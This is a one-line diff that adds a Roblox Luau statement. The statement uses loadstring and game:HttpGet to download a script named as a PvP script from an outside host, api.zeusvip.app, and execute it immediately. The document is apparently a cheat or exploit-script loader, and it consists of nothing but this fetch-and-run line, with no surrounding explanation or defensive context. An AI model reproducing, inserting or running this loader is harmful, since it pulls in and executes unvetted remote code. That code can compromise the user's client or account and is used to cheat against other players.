@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.zeusvip.app/c/ba3e69b3023bfc46-pvp.lua"))()
